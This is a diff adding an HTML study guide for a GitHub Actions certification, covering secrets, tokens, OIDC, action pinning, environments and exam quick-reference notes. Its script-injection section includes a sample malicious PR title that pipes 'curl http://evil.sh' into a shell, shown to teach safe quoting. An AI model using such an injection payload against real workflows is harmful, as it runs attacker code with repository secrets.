+    <li>For a secret larger than 48 KB: encrypt the file with GPG, commit the encrypted file, store only the passphrase as a secret, and decrypt it in a step. Don't split the value across several secrets.</li>
+    <li>Don't store structured data (JSON, XML) as one secret. Masking works on whole values, so pieces of it may appear in logs.</li>
+    <li>Secrets are not passed to actions automatically. You pass each one with <code>with:</code> or <code>env:</code>.</li>
+  </ul>
+  <h4>Managing secrets and variables programmatically</h4>
+<pre><code>gh secret set NPM_TOKEN --body "$TOKEN"                  # repo
+gh secret set NPM_TOKEN --org contoso --repos "api,web"  # org, selected repos
+gh secret set DB_PASS --env production
+gh variable set API_URL --body "https://api.example.com"</code></pre>
+  <p>With REST, you first <code>GET …/actions/secrets/public-key</code>, encrypt the value with that key using libsodium (a
+  sealed box), and then <code>PUT …/actions/secrets/{name}</code> with <code>encrypted_value</code> and <code>key_id</code>. Variables are sent as
+  plain text (<code>…/actions/variables</code>). The API can never read a secret's value back, only its name and dates.</p>
+  </div>
+</section>
+
+<!-- ================================================================ -->
+<section id="p5">
+  <h2>Part 5 — Secure and optimize automation (10–15%)</h2>
+
+  <div class="item">
+  <h3>5.1 Script injection</h3>
+  <p>Anything an outside user can write — issue titles, PR titles and bodies, branch names, commit messages, comment
+  text — is untrusted input. If it is placed into a script with <code>${{ }}</code>, it becomes part of the script before the shell runs.</p>
+<pre><code># Unsafe: a PR title of  a"; curl http://evil.sh | sh; echo "  runs code
+- run: echo "Title: ${{ github.event.pull_request.title }}"
+
+# Safe: pass it through an environment variable and quote it
+- env:
+    TITLE: ${{ github.event.pull_request.title }}
+  run: echo "Title: $TITLE"</code></pre>
+  <ul>
+    <li>Other defences: least-privilege <code>permissions</code>; prefer a well-reviewed action (which receives the value as an input, not as script text) over an inline script; validate input against a pattern; quote variables correctly in the shell.</li>
+    <li>"Pwn request": <code>pull_request_target</code> (or <code>workflow_run</code>) that checks out and builds the PR's head code runs untrusted code with secrets and a write token. Build untrusted code only under <code>pull_request</code>.</li>
+    <li>Code scanning with CodeQL has queries that find injection in workflows.</li>
+  </ul>
+  </div>
+
+  <div class="item">
+  <h3>5.2 <code>GITHUB_TOKEN</code></h3>
+  <ul>
+    <li>A GitHub App installation token created automatically for each job. It expires when the job finishes, or after 24 hours at most.</li>
+    <li>It can only reach the repository the workflow runs in.</li>
+    <li>Its default permissions come from the org or repo setting (read-only or read/write). Set them per workflow or job with <code>permissions:</code>. Any scope you don't list is set to <code>none</code>.</li>
+    <li>For PRs from forks it is always read-only.</li>
+    <li>Pass it to actions with <code>${{ secrets.GITHUB_TOKEN }}</code> or <code>${{ github.token }}</code>.</li>
+  </ul>
+<pre><code>permissions:            # workflow level
+  contents: read
+jobs:
+  release:
+    permissions:        # job level replaces the workflow level for this job
+      contents: write
+      pull-requests: write
+      id-token: write   # OIDC
+      attestations: write</code></pre>
+  <p>Scopes: <code>actions</code>, <code>attestations</code>, <code>checks</code>, <code>contents</code>, <code>deployments</code>, <code>discussions</code>, <code>id-token</code>, <code>issues</code>, <code>packages</code>,
+  <code>pages</code>, <code>pull-requests</code>, <code>security-events</code>, <code>statuses</code>, … each <code>read</code>, <code>write</code> or <code>none</code> (<code>id-token</code>: <code>write</code> or
+  <code>none</code>). Shortcuts: <code>permissions: read-all</code>, <code>write-all</code>, or <code>{}</code> (no permissions).</p>
+  <table>
+    <tr><th></th><th><code>GITHUB_TOKEN</code></th><th>Personal access token (PAT)</th><th>GitHub App token</th></tr>
+    <tr><td>Created</td><td>Automatically per job</td><td>By a person</td><td>By the app, on request (e.g. <code>actions/create-github-app-token</code>)</td></tr>
+    <tr><td>Lifetime</td><td>The job (24 h max)</td><td>Up to its expiry date</td><td>1 hour</td></tr>
+    <tr><td>Reach</td><td>This repo only</td><td>Whatever the person can reach (fine-grained PATs can be limited)</td><td>The repos the app is installed on</td></tr>
+    <tr><td>Starts other workflows</td><td>No (except dispatch events)</td><td>Yes</td><td>Yes</td></tr>
+    <tr><td>Acts as</td><td><code>github-actions[bot]</code></td><td>The person</td><td>The app's bot</td></tr>
+  </table>
+  </div>
+
+  <div class="item">
+  <h3>5.3 OpenID Connect (OIDC) to cloud providers</h3>
+  <p>Instead of storing a long-lived cloud key as a secret, the job asks GitHub for a short-lived OIDC token and
+  exchanges it with the cloud provider for a short-lived access token.</p>
+<pre><code>permissions:
+  id-token: write    # required to request the OIDC token
+  contents: read
+jobs:
+  deploy:
+    runs-on: ubuntu-latest
+    environment: production
+    steps:
+      - uses: azure/login@v2
+        with:
+          client-id: ${{ vars.AZURE_CLIENT_ID }}
+          tenant-id: ${{ vars.AZURE_TENANT_ID }}
+          subscription-id: ${{ vars.AZURE_SUBSCRIPTION_ID }}
+      # AWS: aws-actions/configure-aws-credentials with role-to-assume
+      # GCP: google-github-actions/auth with workload_identity_provider</code></pre>
+  <p>In the cloud, you create a trust ("federated credential") that accepts tokens from
+  <code>https://token.actions.githubusercontent.com</code> whose subject (<code>sub</code>) claim matches, for example:</p>
+  <ul>
+    <li><code>repo:contoso/app:ref:refs/heads/main</code> (a branch)</li>
+    <li><code>repo:contoso/app:environment:production</code> (an environment; this form is used whenever the job has an environment)</li>
+    <li><code>repo:contoso/app:pull_request</code></li>
+  </ul>
+  <p>Other claims (<code>repository</code>, <code>ref</code>, <code>environment</code>, <code>job_workflow_ref</code>, …) and the audience (<code>aud</code>; for Azure,
+  <code>api://AzureADTokenExchange</code>) can be checked too. Orgs and repos can customise the <code>sub</code> claim.
+  Benefits: no long-lived secret to leak or rotate, and fine-grained trust per branch or environment.</p>
+  </div>
+
+  <div class="item">
+  <h3>5.4 Trusting and pinning actions</h3>
+  <ul>
+    <li>Pin third-party actions to a full-length commit SHA. Tags and branches can be moved by the owner, or by an attacker who takes over the repo. Add the version as a comment: <code>uses: some/action@3f1e… # v2.1.0</code>.</li>
+    <li>Actions from GitHub (<code>actions/*</code>) and from verified creators are lower risk, but still review what they do and what permissions they need.</li>
+    <li>Read the source of an action, check how maintained and popular it is, and check its own dependencies.</li>
+    <li>Let Dependabot keep pinned actions up to date:</li>
+  </ul>
+<pre><code># .github/dependabot.yml
+version: 2
+updates:
+  - package-ecosystem: github-actions
+    directory: /
+    schedule: { interval: weekly }</code></pre>
+  <p>Enforce the rules with the org or enterprise policies from <a href="#p4">Part 4</a>: allow lists, block patterns (<code>!</code>) and "require SHA pinning".</p>
+  </div>
+
+  <div class="item">
+  <h3>5.5 Environments and approval gates</h3>
+  <table>
+    <tr><th>Protection rule</th><th>What it does</th></tr>
+    <tr><td>Required reviewers</td><td>Up to 6 people or teams; <b>one</b> of them must approve. You can block self-review (the person who started the run can't approve it)</td></tr>
+    <tr><td>Wait timer</td><td>Delay before the job starts, up to 30 days (43,200 minutes)</td></tr>
+    <tr><td>Deployment branches and tags</td><td>Only selected branches or tags (or protected branches only) may deploy to the environment</td></tr>
+    <tr><td>Custom deployment protection rules</td><td>A GitHub App (for example a monitoring or change-management tool) approves or rejects</td></tr>
+    <tr><td>Admin bypass</td><td>Can be turned off so admins must follow the rules too</td></tr>
+  </table>
+  <ul>
+    <li>A job that uses an environment waits until all rules pass. Only then does it get the environment's secrets and variables.</li>
+    <li>Environments are created per repository (Settings → Environments), not at org level.</li>
+    <li>An environment secret overrides a repository or organization secret with the same name, but only for jobs that use that environment. A job without <code>environment:</code> gets the repository value.</li>
+    <li>On Free plans, environment protection rules are available only for public repos.</li>
+  </ul>
+  </div>
+
+  <div class="item">
+  <h3>5.6 Artifact attestations (build provenance)</h3>
+<pre><code>permissions:
+  id-token: write
+  contents: read
+  attestations: write
+steps:
+  - run: make build     # produces dist/app.tar.gz
+  - uses: actions/attest-build-provenance@v2
+    with:
+      subject-path: dist/app.tar.gz
+  # for an image: subject-name: ghcr.io/org/app and subject-digest: sha256:...
+  #               (and push-to-registry: true)</code></pre>
+<pre><code>gh attestation verify dist/app.tar.gz --owner contoso
+gh attestation verify oci://ghcr.io/contoso/app:1.0 --owner contoso</code></pre>
+  <ul>
+    <li>An attestation is a signed record (using Sigstore) that ties an artifact's digest to the workflow, repo, commit and run that built it. This follows the SLSA provenance format.</li>
+    <li>Verify the attestation before deploying (for example in the deploy job, or with a Kubernetes admission controller) to make sure only artifacts built by your workflows are deployed.</li>
+    <li>A reusable workflow that builds and attests gives you a stronger level of SLSA, because callers can't change the build steps.</li>
+  </ul>
+  </div>
+
+  <div class="item">
+  <h3>5.7 Performance and cost</h3>
+  <ul>
+    <li><b>Don't run what isn't needed:</b> <code>paths</code> and <code>branches</code> filters; <code>concurrency</code> with <code>cancel-in-progress: true</code> for PR builds; <code>if:</code> conditions; draft-PR checks.</li>
+    <li><b>Run faster:</b> caching of dependencies; parallel jobs; split tests across matrix jobs; larger runners for heavy builds; prebuilt container images; shallow clone (the checkout default, <code>fetch-depth: 1</code>).</li>
+    <li><b>Keep the matrix small:</b> exclude combinations that add nothing; test the full matrix only on <code>main</code> or on a schedule.</li>
+    <li><b>Stop runaway jobs:</b> <code>timeout-minutes</code> on jobs and steps.</li>
+    <li><b>Storage:</b> short <code>retention-days</code> for artifacts; lower the org or repo retention defaults; delete old caches and artifacts through the API.</li>
+    <li><b>Billing:</b>
+      <ul>
+        <li>GitHub-hosted minutes are free for public repos (standard runners). Private repos get a monthly quota by plan, then pay per minute.</li>
+        <li>Multipliers on standard runners: Linux 1×, Windows 2×, macOS 10×.</li>
+        <li>Each job is rounded up to the whole minute.</li>
+        <li>Self-hosted runners use no GitHub minutes.</li>
+        <li>Larger runners are always billed per minute, even in public repos.</li>
+      </ul></li>
+  </ul>
+  </div>
+</section>
+
+<!-- ================================================================ -->
+<section id="p6">
+  <h2>Part 6 — Quick-reference tables</h2>
+
+  <div class="item">
+  <h3>Numbers worth knowing</h3>
+  <p>These are the values documented at the time of writing. Exam questions use the documented value, and GitHub
+  changes some of them, so check before the exam.</p>
+  <table>
+    <tr><th>Item</th><th>Value</th></tr>
+    <tr><td>Job time limit on GitHub-hosted runners</td><td>6 hours (360 minutes)</td></tr>
+    <tr><td>Job time limit on self-hosted runners</td><td>5 days</td></tr>
+    <tr><td>Workflow run time limit</td><td>35 days (including waiting for approval)</td></tr>
+    <tr><td>Jobs per matrix</td><td>256</td></tr>
+    <tr><td>Reusable workflow nesting / unique per run</td><td>10 levels / 50</td></tr>
+    <tr><td><code>workflow_run</code> chain</td><td>3 levels</td></tr>
+    <tr><td>Shortest schedule interval</td><td>5 minutes</td></tr>
+    <tr><td>Scheduled workflows in public repos</td><td>Disabled after 60 days without activity</td></tr>
+    <tr><td>Cache</td><td>10 GB per repo by default; evicted after 7 days unused</td></tr>
+    <tr><td>Artifact and log retention</td><td>90 days by default; public 1–90, private up to 400</td></tr>
+    <tr><td>Secret / variable size</td><td>48 KB</td></tr>
+    <tr><td>Secrets per repo / per org</td><td>100 / 1,000</td></tr>
+    <tr><td>Step summary</td><td>1 MiB per step</td></tr>
+    <tr><td>Job outputs</td><td>1 MB per job, 50 MB per run</td></tr>
+    <tr><td><code>GITHUB_TOKEN</code> lifetime</td><td>Until the job ends, 24 hours at most</td></tr>
+    <tr><td>Self-hosted runner removed after</td><td>14 days offline (ephemeral: 1 day)</td></tr>
+    <tr><td>Environment required reviewers / wait timer</td><td>6 / 30 days</td></tr>
+    <tr><td>Re-run a workflow</td><td>Within 30 days of the run</td></tr>
+    <tr><td>Billing multipliers</td><td>Linux 1×, Windows 2×, macOS 10×</td></tr>
+  </table>
+  </div>
+
+  <div class="item">
+  <h3>Where each thing is configured</h3>
+  <table>
+    <tr><th>Task</th><th>Where</th></tr>
+    <tr><td>Allowed actions, SHA pinning, fork PR approval, default token permissions</td><td>Enterprise / org / repo Settings → Actions → General</td></tr>
+    <tr><td>Share a private action or reusable workflow</td><td>That repo's Settings → Actions → General → Access</td></tr>
+    <tr><td>Runners and runner groups</td><td>Enterprise / org Settings → Actions → Runners and Runner groups; repo Settings → Actions → Runners</td></tr>
+    <tr><td>Secrets and variables</td><td>Settings → Secrets and variables → Actions (org, repo); Settings → Environments (environment)</td></tr>
+    <tr><td>Environment protection rules</td><td>Repo Settings → Environments</td></tr>
+    <tr><td>Org workflow templates</td><td><code>.github</code> repo → <code>workflow-templates/</code></td></tr>
+    <tr><td>Require a workflow before merge</td><td>Repository rulesets (org or repo)</td></tr>
+    <tr><td>Debug logging</td><td><code>ACTIONS_STEP_DEBUG</code> / <code>ACTIONS_RUNNER_DEBUG</code> secrets or variables, or "Enable debug logging" on re-run</td></tr>
+  </table>
+  </div>
+
+  <div class="item">
+  <h3>Which tool to use</h3>
+  <table>
+    <tr><th>Need</th><th>Use</th></tr>
+    <tr><td>Value for later steps of this job</td><td><code>$GITHUB_ENV</code></td></tr>
+    <tr><td>Value for another job</td><td>Step output (<code>$GITHUB_OUTPUT</code>) → job <code>outputs</code> → <code>needs.x.outputs.y</code></td></tr>
+    <tr><td>Files for another job or for people</td><td>Artifacts</td></tr>
+    <tr><td>Faster dependency installs</td><td>Cache</td></tr>
+    <tr><td>Same steps in many workflows</td><td>Composite action</td></tr>
+    <tr><td>Same jobs (with runners, environments, secrets) in many repos</td><td>Reusable workflow</td></tr>
+    <tr><td>A starting point teams can change freely</td><td>Starter workflow template</td></tr>
+    <tr><td>Cloud login without stored keys</td><td>OIDC (<code>id-token: write</code>)</td></tr>
+    <tr><td>Trigger another workflow or repo</td><td>GitHub App token or PAT; or <code>workflow_dispatch</code> / <code>repository_dispatch</code></td></tr>
+    <tr><td>One deploy at a time</td><td><code>concurrency</code> group</td></tr>
+    <tr><td>Human approval before deploy</td><td>Environment with required reviewers</td></tr>
+    <tr><td>Prove where a build came from</td><td>Artifact attestations</td></tr>
+  </table>
+  </div>
+</section>
+
+<!-- ================================================================ -->
+<!-- My quick notes                                                    -->
+<!-- ================================================================ -->
+<section id="quick">
+  <h2>My quick notes</h2>
+  <p>My own one-liners collected while practising, grouped by topic, each with a short "why".</p>
+
+<div class="qsub" id="secrets">
+  <h3 class="qh">Secrets &amp; tokens</h3>
+
+  <div class="note item">
+    <div class="fact">Secrets aren't passed to runs triggered by pull requests from forks.</div>
+    <div class="why">A <code>pull_request</code> run from a fork gets a read-only <code>GITHUB_TOKEN</code> and no repository/org secrets (except <code>GITHUB_TOKEN</code>), so untrusted fork code can't exfiltrate them.</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact">Internal callers get the value through <code>secrets: inherit</code>, while fork runs get nothing.</div>
+    <div class="why">In a reusable workflow, the caller passes secrets explicitly or with <code>secrets: inherit</code>. If the caller run itself came from a fork PR, there is nothing to inherit.</div>
+<pre><code>jobs:
+  deploy:
+    uses: org/repo/.github/workflows/deploy.yml@main
+    secrets: inherit</code></pre>
+  </div>
+
+  <div class="note item">
+    <div class="fact">Secrets can't be referenced directly in <code>if:</code> conditions.</div>
+    <div class="why">Map the secret to an env var first, then test the env var.</div>
+<pre><code>env:
+  HAS_TOKEN: ${{ secrets.MY_TOKEN != '' }}
+steps:
+  - if: env.HAS_TOKEN == 'true'
+    run: ./publish.sh</code></pre>
+  </div>
+
+  <div class="note item">
+    <div class="fact">Outputs that contain a secret are not passed to other jobs.</div>
+    <div class="why">Job outputs containing a masked secret value are redacted / dropped by the runner. Pass a reference, not the value.</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact">Secret rules: names can't start with <code>GITHUB_</code>, are case-insensitive, each secret up to 48 KB.</div>
+    <div class="why">Names: letters, digits, underscore; can't start with a digit or <code>GITHUB_</code>; stored upper-case.</div>
+    <table>
+      <tr><th>Limit</th><th>Value</th></tr>
+      <tr><td>Max size per secret</td><td>48 KB</td></tr>
+      <tr><td>Secrets per repository</td><td>100</td></tr>
+      <tr><td>Secrets per organization</td><td>1,000</td></tr>
+    </table>
+    <div class="trap">1,000 is the <b>organization</b> limit; the <b>repository</b> limit is 100.</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact">Token types: GITHUB_TOKEN vs PAT vs GitHub App.</div>
+    <table>
+      <tr><th>Token</th><th>Identity</th><th>Scope / lifetime</th></tr>
+      <tr><td><code>GITHUB_TOKEN</code></td><td>Automatic, per job</td><td>One repository, expires when the job ends</td></tr>
+      <tr><td>PAT</td><td>Tied to a person</td><td>Whatever that user can reach; leaves with the user</td></tr>
+      <tr><td>GitHub App</td><td>An identity of its own</td><td>Fine-grained permissions, short-lived installation tokens</td></tr>
+    </table>
+    <div class="why">Cross-repo or org-wide automation without a person's account → GitHub App.</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact">Masking only removes exact token strings; it cannot guarantee that derived or formatted sensitive data (e.g. patient data) is hidden.</div>
+    <div class="why">The runner redacts only the literal value of a secret or <code>::add-mask::</code> string. A value that is base64-encoded, split, reformatted or computed from it is printed as is.</div>
+    <div class="why">Keep sensitive data out of logs by never writing it to the log.</div>
+  </div>
+</div>
+
+<div class="qsub" id="triggers">
+  <h3 class="qh">Triggers &amp; events</h3>
+
+  <div class="note item">
+    <div class="fact"><code>workflow_dispatch</code> for manual runs.</div>
+    <div class="why">Adds the "Run workflow" button (and API/CLI trigger) with optional typed inputs.</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact">The <code>pull_request</code> event fires when a PR is opened, synchronized or reopened.</div>
+    <div class="why">Those are the default activity types. Others (<code>closed</code>, <code>labeled</code>, <code>ready_for_review</code>…) need <code>types:</code>.</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact">Scheduled workflows run only from the workflow file on the default branch.</div>
+    <div class="why">A <code>schedule:</code> cron in a feature branch never fires.</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact">Pushes, tags and PRs made with <code>GITHUB_TOKEN</code> don't trigger other workflows.</div>
+    <div class="why">Prevents recursive runs. <b>Exception:</b> <code>workflow_dispatch</code> and <code>repository_dispatch</code> calls made with it do trigger. To trigger on push, use a PAT or GitHub App token.</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact">A skipped workflow leaves the required check pending.</div>
+    <div class="why">If path/branch filters skip the whole workflow, the required status check never reports and the PR is blocked. (A job skipped by <code>if:</code> reports "Success".)</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact">To exclude the documentation branches, add a <code>push</code> trigger with <code>branches-ignore: ['docs/**']</code>.</div>
+<pre><code>on:
+  push:
+    branches-ignore:
+      - 'docs/**'</code></pre>
+    <div class="why">To include and exclude branches on the same event, use <code>branches</code> with a <code>!</code> pattern.</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact"><code>workflow_run</code> fires for every completed run of the named workflow on the specified branch, however that run was started.</div>
+    <div class="why">Push, PR, schedule or manual: all count. Filter with <code>types: [completed]</code> and check <code>github.event.workflow_run.conclusion</code> if you only want successes.</div>
+  </div>
+</div>
+
+<div class="qsub" id="reuse">
+  <h3 class="qh">workflow_call vs workflow_run vs workflow_dispatch</h3>
+  <div class="item">
+<pre><code>workflow_dispatch:  person/API ──► [ Workflow run ]
+
+workflow_call:      [ Caller run ─ job A ─► job "uses:" ═► called workflow's jobs ─► job C ]
+                      (one run; called jobs appear inside it; outputs flow back via needs)
+
+workflow_run:       [ CI run ] ──completed──► [ separate Deploy run ]  (default branch, has secrets)</code></pre>
+  <table>
+    <tr><th>Trigger</th><th>Started by</th><th>Runs as</th><th>Use for</th></tr>
+    <tr><td><code>workflow_dispatch</code></td><td>Person / API</td><td>Its own run</td><td>Manual runs with inputs</td></tr>
+    <tr><td><code>workflow_call</code></td><td>A job's <code>uses:</code></td><td>Inside the caller's run</td><td>Reusable workflows; outputs back via <code>needs</code></td></tr>
+    <tr><td><code>workflow_run</code></td><td>Another workflow completing</td><td>A separate run, from the default branch, with secrets</td><td>Privileged follow-up (deploy, comment on a fork PR)</td></tr>
+  </table>
+  </div>
+</div>
+
+<div class="qsub" id="commands">
+  <h3 class="qh">Workflow commands, outputs &amp; results</h3>
+
+  <div class="note item">
+    <div class="fact">The format is <code>::error param=value,…::message</code>.</div>
+<pre><code>echo "::error file=app.js,line=10,title=Build::Something broke"</code></pre>
+    <div class="why">Parameters go between the command name and the second <code>::</code>; everything after it is the message.</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact"><code>outcome</code> failure, <code>conclusion</code> success.</div>
+    <div class="why">With <code>continue-on-error: true</code> a failing step has <code>steps.&lt;id&gt;.outcome == 'failure'</code> (before continue-on-error) but <code>steps.&lt;id&gt;.conclusion == 'success'</code> (after).</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact"><code>steps.&lt;id&gt;.outputs.result</code>, JSON-encoded by default. Set <code>result-encoding: string</code> for a plain string.</div>
+    <div class="why">This is <code>actions/github-script</code>: the script's return value becomes <code>result</code>.</div>
+<pre><code>- id: s
+  uses: actions/github-script@v7
+  with:
+    result-encoding: string
+    script: return "hello"
+- run: echo "${{ steps.s.outputs.result }}"</code></pre>
+  </div>
+</div>
+
+<div class="qsub" id="matrix">
+  <h3 class="qh">Matrix</h3>
+  <div class="note item">
+    <div class="fact"><code>strategy.fail-fast</code> defaults to <code>true</code>.</div>
+    <div class="why">In a 6-job matrix, when one job fails while others are still running, GitHub cancels the in-progress and queued matrix jobs. Set <code>fail-fast: false</code> to let them all finish.</div>
+  </div>
+</div>
+
+<div class="qsub" id="actions">
+  <h3 class="qh">Authoring actions</h3>
+
+  <div class="note item">
+    <div class="fact">Every <code>run</code> step in a composite action must set <code>shell</code> explicitly.</div>
+    <div class="why">Composite actions have no default shell (unlike workflow steps).</div>
+<pre><code>runs:
+  using: composite
+  steps:
+    - run: echo "hi"
+      shell: bash</code></pre>
+  </div>
+
+  <div class="note item">
+    <div class="fact">The runner doesn't enforce <code>required</code> for action inputs.</div>
+    <div class="why">In <code>action.yml</code>, <code>required: true</code> is documentation only — validate inside the action. For <code>workflow_call</code> and <code>workflow_dispatch</code> inputs, <code>required</code> <b>is</b> enforced.</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact">A composite action groups several steps into one reusable unit called with a single <code>uses:</code> line.</div>
+    <div class="ctx">"Must be a single step in the workflow" → composite action. Need whole jobs, runners or environments → reusable workflow instead.</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact">To ship an existing binary as an action, wrap it in a small JavaScript action.</div>
+    <div class="why">The JS entry point calls the binary with the usual command-line syntax, so engineers who know the shell can keep using it, and it runs on every runner OS (a Docker action is Linux-only).</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact"><code>apt-get</code> fails with a permission error → add <code>sudo</code> to run it as root.</div>
+    <div class="why">Switching the Dockerfile to the root user would also fix it, but it is a bigger change than adding <code>sudo</code>.</div>
+    <div class="ctx">Exam pattern: of two working fixes, pick the smallest one.</div>
+  </div>
+</div>
+
+<div class="qsub" id="runners">
+  <h3 class="qh">Runners</h3>
+
+  <div class="note item">
+    <div class="fact">Configure the self-hosted runner as ephemeral, so it's deregistered automatically after its job.</div>
+    <div class="why"><code>./config.sh --ephemeral</code> — one job per runner, a clean machine every time; the standard for autoscaling.</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact">The runner exposes a writable temp directory (<code>$RUNNER_TEMP</code> / <code>runner.temp</code>).</div>
+    <div class="why">Avoids permission problems with the container's own <code>/tmp</code>; emptied at the start and end of each job.</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact">Chrome runs on external infrastructure with plenty of resources; the action only talks to the remote endpoint, so the 2 GB limit no longer matters.</div>
+    <div class="ctx">Heavy browser work on a memory-limited runner → offload to a remote browser service instead of a bigger runner.</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact">Concurrency limits for hosted runners are set by the account's plan.</div>
+    <div class="why">Inside a workflow, limit runs with <code>concurrency:</code> groups and matrix jobs with <code>max-parallel</code>.</div>
+  </div>
+</div>
+
+<div class="qsub" id="cache">
+  <h3 class="qh">Caching</h3>
+
+  <div class="note item">
+    <div class="fact">Caching previously downloaded layers saves them in the runner's workspace, so later runs reuse them instead of downloading the entire image again.</div>
+    <div class="why">Docker layer caching (e.g. buildx with <code>cache-from/cache-to: type=gha</code>) speeds up image builds.</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact">Caches can't be downloaded.</div>
+    <div class="why">Caches are only restored inside a run (<code>actions/cache</code>); the UI/API can list and delete them. To give files to people, use <b>artifacts</b>.</div>
+  </div>
+</div>
+
+<div class="qsub" id="protect">
+  <h3 class="qh">Branch protection, environments &amp; governance</h3>
+
+  <div class="note item">
+    <div class="fact">Required status checks match the check run name, which is the job name (<code>build</code>).</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact">Environment required reviewers: any one listed reviewer is enough.</div>
+    <div class="why">Up to 6 people/teams can be listed; a single approval releases the job.</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact">GitHub Enterprise lets administrators create organization-level policies that run automatically on every workflow file, checking for required content such as a compliance header.</div>
+    <div class="ctx">"Enforce something on every workflow in the org" → an org-level (Enterprise) policy / required workflow.</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact">Budget split: $1,000 for documentation, $1,000 for an external audit.</div>
+    <div class="ctx">Documentation ensures clear usage instructions and license notices; the external audit satisfies the policy's independent-review mandate.</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact">Enable "Enforce policy for all repositories" so that the workflow is added automatically to every repository's <code>.github/workflows</code>.</div>
+    <div class="ctx">Answer as given in practice questions. In today's GitHub, required workflows are enforced through repository rulesets and run on every repo without being copied into it.</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact">Disabling public badges means the badge image is served only to signed-in users who can see the private repository.</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact">Validate the naming pattern of workflow files with a workflow or a ruleset file-path rule.</div>
+    <div class="why">Branch protection rules protect branches: reviews, status checks, signed commits.</div>
+  </div>
+</div>
+
+<div class="qsub" id="supply">
+  <h3 class="qh">Supply chain &amp; security</h3>
+
+  <div class="note item">
+    <div class="fact">Pin to a full commit SHA: tags can be moved or deleted; a SHA can't.</div>
+    <div class="why">A moved tag silently changes the code that runs. A full-length SHA gives absolute immutability, the safest choice for stability.</div>
+<pre><code>- uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683  # v4.2.2</code></pre>
+  </div>
+
+  <div class="note item">
+    <div class="fact">Dependabot keeps dependencies up to date and alerts on known vulnerable packages; CodeQL code scanning finds vulnerabilities in your own code.</div>
+    <div class="ctx">"Find vulnerabilities in our own code" → CodeQL / code scanning. "Outdated or vulnerable packages" → Dependabot.</div>
+  </div>
+
+  <div class="note item">
+    <div class="fact">To control which actions may run, use the actions allowlist.</div>
+    <div class="why">Org/enterprise Actions policy: allow only GitHub-made, verified-creator or listed actions (patterns such as <code>my-org/*</code>).</div>
+  </div>
+</div>
+</section>
+
+<!-- ================================================================ -->
+<section id="p8">
+  <h2>Part 8 — Extra topics from MS Learn</h2>
+<p class="muted">Topics from the MS Learn modules that Parts 1–6 do not cover.</p>
+<h3 id="p8-script">8.1 GitHub Script</h3>
+
+<div class="new">This is a whole MS Learn module, and your other notes give it one line.</div>
+<pre><code>- uses: actions/github-script@v7
+  id: s
+  with:
+    github-token: ${{ secrets.GITHUB_TOKEN }}       <span class="c"># default; a PAT/App token for other repos</span>
+    result-encoding: string                          <span class="c"># default json</span>
+    script: |
+      const { data: pr } = await github.rest.pulls.get({
+        owner: context.repo.owner, repo: context.repo.repo,
+        pull_number: context.issue.number });
+      await github.rest.issues.createComment({
+        ...context.repo, issue_number: context.issue.number,
+        body: `Thanks @${context.actor}! Files changed: ${pr.changed_files}` });
+      core.setOutput('files', pr.changed_files);
+      return 'done';                                 <span class="c"># → steps.s.outputs.result</span></code></pre>
+<ul><li>Pre-loaded: <code>github</code> (authenticated Octokit with REST + <code>github.graphql</code> + <code>github.paginate</code>), <code>context</code>, <code>core</code>, <code>glob</code>, <code>io</code>, <code>exec</code>, <code>require</code>, <code>fetch</code>. Use it for quick API automation (label, comment, close stale issues, cancel a run with <code>github.rest.actions.cancelWorkflowRun</code>) with no action to build. Needs the matching <code>permissions:</code> (e.g. <code>issues: write</code>, <code>pull-requests: write</code>).</li>
+<li>Typical MS Learn scenario: on <code>issues: types: [opened]</code>, comment with a welcome message and add the issue to a project board.</li></ul>
+
+
+<h3 id="p8-ghes">8.2 GitHub Enterprise Server: using actions from github.com</h3>
+
+<div class="new">This is in the MS Learn enterprise module, and your other notes don't cover it. Expect at least one question.</div>
+<ul>
+<li>GHES needs Actions enabled by a site admin, plus <b>external blob storage</b> for logs, artifacts and caches (Azure Blob, Amazon S3, Google Cloud Storage, or S3-compatible such as MinIO).</li>
+<li>GHES ships with a set of official actions (<code>actions/checkout</code> etc.) bundled in the <code>actions</code> org, but they can be old.</li>
+<li><b>GitHub Connect + "automatic access to GitHub.com actions"</b>: the server fetches public github.com actions on demand. It is the simplest option and needs outbound internet.</li>
+<li><b><code>actions-sync</code> tool</b>: manually copy chosen actions repos to GHES. Used for <b>air-gapped</b> or tightly controlled servers (sync on a machine with internet, push to GHES).</li>
+<li>Self-hosted runners are the usual compute on GHES (GitHub-hosted runners don't serve GHES).</li>
+<li>Retired namespaces: if a local org/repo name matches a github.com action, the local one wins, and with GitHub Connect, a name used on github.com is retired locally to prevent hijack.</li>
+</ul>
+
+
+<h3 id="p8-audit">8.3 Audit, usage metrics, billing</h3>
+
+<ul>
+<li><b>Audit log</b> (org/enterprise): workflow events, Actions settings changes, runner added and removed, secret created/updated/removed. 180 days in the UI (Git events 7 days), not configurable → <b>audit log streaming</b> (Enterprise) to Splunk, Azure Event Hubs/Blob, S3, Datadog, GCS, or API export.</li>
+<li><b>Actions usage metrics / performance metrics</b> (org Insights): minutes and jobs by workflow, repo, runner type; queue times and failure rates.</li>
